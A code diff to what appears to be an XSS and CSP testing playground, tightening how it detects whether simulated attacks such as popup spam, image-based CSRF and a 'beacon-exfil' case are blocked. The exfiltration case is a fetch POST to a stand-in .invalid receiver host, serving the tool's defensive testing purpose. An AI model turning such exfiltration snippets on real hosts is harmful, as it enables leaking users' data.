@@ -82,6 +82,7 @@ const buildCodes = (slug: string, url: string): ITestCode | null => {
   const observeFrame = (frameScript: string) =>
     observe(
       `addEventListener('message', function (event) {
+    if (event.source !== frame.contentWindow) return;
     var match = /^xss-playground:(worked|blocked)$/.exec(event.data);
     if (match) report(match[1]);
   });
@@ -90,11 +91,13 @@ const buildCodes = (slug: string, url: string): ITestCode | null => {
   frame.srcdoc = "<script>${frameScript}<\\/script>";
   document.body.append(frame);`
     );
-  /** 요청이 CSP에 막혔는지 본다. .invalid 주소라 실제로 나가는 데이터는 없다. */
+  /** 이 요청이 CSP에 막혔는지 본다. .invalid 주소라 실제로 나가는 데이터는 없다. */
   const observeRequest = (request: string) =>
     observe(
       `var result = 'worked';
-  addEventListener('securitypolicyviolation', function () { result = 'blocked'; });
+  addEventListener('securitypolicyviolation', function (event) {
+    if (event.disposition === 'enforce' && /example\\.invalid/.test(event.blockedURI)) result = 'blocked';
+  });
   function finish() { setTimeout(function () { report(result); }, 100); }
   ${request}`
     );
@@ -168,7 +171,7 @@ const buildCodes = (slug: string, url: string): ITestCode | null => {
     case "popup-spam":
       return single(
         "click",
-        `<button onclick="window.open('${url}#at='+${AT})">${label}</button>`
+        `<button onclick="window.open('${url}#at='+${AT},'_blank','noopener')">${label}</button>`
       );
     case "delayed-attack":
       return single(
@@ -227,11 +230,11 @@ const buildCodes = (slug: string, url: string): ITestCode | null => {
       );
     case "beacon-exfil":
       return observeRequest(
-        `fetch('https://receiver.example.invalid/', { method: 'POST', mode: 'no-cors', body: 'xss-playground' }).catch(finish);`
+        `fetch('https://receiver.example.invalid/', { method: 'POST', mode: 'no-cors', body: 'xss-playground' }).then(finish, finish);`
       );
     case "csrf-image":
       return observeRequest(`var image = new Image();
-  image.onerror = finish;
+  image.onload = image.onerror = finish;
   image.src = 'https://images.example.invalid/';`);
     case "history-pollution":
       return observe(`try {
